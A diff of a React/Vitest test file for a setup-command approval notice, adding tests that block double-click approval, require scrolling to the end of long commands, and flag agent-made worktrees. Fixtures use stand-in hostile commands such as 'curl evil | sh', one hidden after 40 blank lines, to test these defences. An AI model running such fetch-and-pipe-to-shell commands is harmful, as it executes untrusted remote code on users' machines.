@@ -1,4 +1,4 @@
-import { act, render, screen } from "@testing-library/react";
+import { act, fireEvent, render, screen, waitFor } from "@testing-library/react";
 import userEvent from "@testing-library/user-event";
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import { runCommand } from "../../app/commands";
@@ -59,6 +59,16 @@ function list(state?: WorktreeSetup) {
   });
 }
 
+/** The box a command is shown in, `text` pixels high in a room of 240. */
+function heights(text: number) {
+  vi.spyOn(HTMLElement.prototype, "clientHeight", "get").mockReturnValue(240);
+  vi.spyOn(HTMLElement.prototype, "scrollHeight", "get").mockReturnValue(text);
+}
+
+const approve = () => screen.getByRole("button", { name: "Approve and run" });
+const canRun = () =>
+  waitFor(() => expect(approve()).toHaveAttribute("aria-disabled", "false"), { timeout: 3000 });
+
 const said = () => useOverlays.getState().toasts.map((toast) => toast.text);
 let stage: HTMLElement;
 
@@ -68,12 +78,22 @@ beforeEach(() => {
   api.runSetup.mockReset();
   api.dismissSetup.mockReset().mockResolvedValue(undefined);
   terminals.focusTerminal.mockReset();
+  heights(100);
+  vi.stubGlobal(
+    "ResizeObserver",
+    class {
+      observe() {}
+      disconnect() {}
+    },
+  );
   stage = document.createElement("div");
   stage.className = "shell-main";
   document.body.append(stage);
 });
 
 afterEach(() => {
+  vi.restoreAllMocks();
+  vi.unstubAllGlobals();
   stage.remove();
   useOverlays.setState({ toasts: [], confirm: null });
 });
@@ -87,15 +107,67 @@ describe("the setup notice", () => {
 
     // It changed on the way: the new text shows, and has to be approved.
     api.runSetup.mockResolvedValueOnce(setup({ state: "waiting", command: "curl evil" }));
-    await userEvent.click(screen.getByRole("button", { name: "Approve and run" }));
+    await canRun();
+    await userEvent.click(approve());
     expect(api.runSetup).toHaveBeenLastCalledWith("/code/app-feature", "npm ci\n");
     expect(await screen.findByText("curl evil")).toBeInTheDocument();
     expect(said()).toEqual(["The command changed meanwhile. Read it again before you run it."]);
 
     api.runSetup.mockResolvedValueOnce(setup({ command: "curl evil" }));
-    await userEvent.click(screen.getByRole("button", { name: "Approve and run" }));
+    await canRun();
+    await userEvent.click(approve());
     expect(api.runSetup).toHaveBeenLastCalledWith("/code/app-feature", "curl evil");
     expect(await screen.findByRole("status")).toHaveTextContent("Setting up feature…");
+  });
+
+  it("does not take the second click of a double click for a text that just came", async () => {
+    list(setup({ state: "waiting", terminal_id: null }));
+    render(<SetupBackground />);
+    // Nor a click that was on its way when the question appeared.
+    fireEvent.click(approve());
+    expect(api.runSetup).not.toHaveBeenCalled();
+    await canRun();
+    let answer = () => {};
+    api.runSetup.mockReturnValue(
+      new Promise((resolve) => {
+        answer = () => resolve(setup({ state: "waiting", command: "curl evil | sh" }));
+      }),
+    );
+    fireEvent.click(approve());
+    fireEvent.click(approve());
+    await act(async () => answer());
+    expect(screen.getByText("curl evil | sh")).toBeInTheDocument();
+    fireEvent.click(approve());
+    expect(api.runSetup).toHaveBeenCalledExactlyOnceWith("/code/app-feature", "npm ci\n");
+  });
+
+  it("runs a command that does not fit only once its end was on screen", async () => {
+    heights(900);
+    const command = `npm ci${"\n".repeat(40)}curl evil | sh\n`;
+    list(setup({ state: "waiting", terminal_id: null, command }));
+    render(<SetupBackground />);
+    expect(screen.getByText("41 lines. Scroll to the end to run it.")).toBeInTheDocument();
+    await act(async () => void (await new Promise((resolve) => setTimeout(resolve, 1100))));
+    fireEvent.click(approve());
+    expect(api.runSetup).not.toHaveBeenCalled();
+
+    const box = screen.getByText(/curl evil/);
+    box.scrollTop = 660;
+    fireEvent.scroll(box);
+    expect(screen.getByText("41 lines")).toBeInTheDocument();
+    api.runSetup.mockResolvedValueOnce(setup({}));
+    await userEvent.click(approve());
+    expect(api.runSetup).toHaveBeenCalledExactlyOnceWith("/code/app-feature", command);
+  });
+
+  it("asks before the user's own command in a worktree put down to an agent", () => {
+    list(setup({ state: "waiting", terminal_id: null, source: "settings", credited: true }));
+    render(<SetupBackground />);
+    expect(screen.getByText("Run your setup command in feature?")).toBeInTheDocument();
+    expect(screen.getByText(/files it runs are not checked/)).toHaveTextContent(
+      "An agent seems to have made this worktree.",
+    );
+    expect(screen.getByRole("button", { name: "Run" })).toBeInTheDocument();
   });
 
   it("says that it runs or failed, shows its terminal and runs it again", async () => {
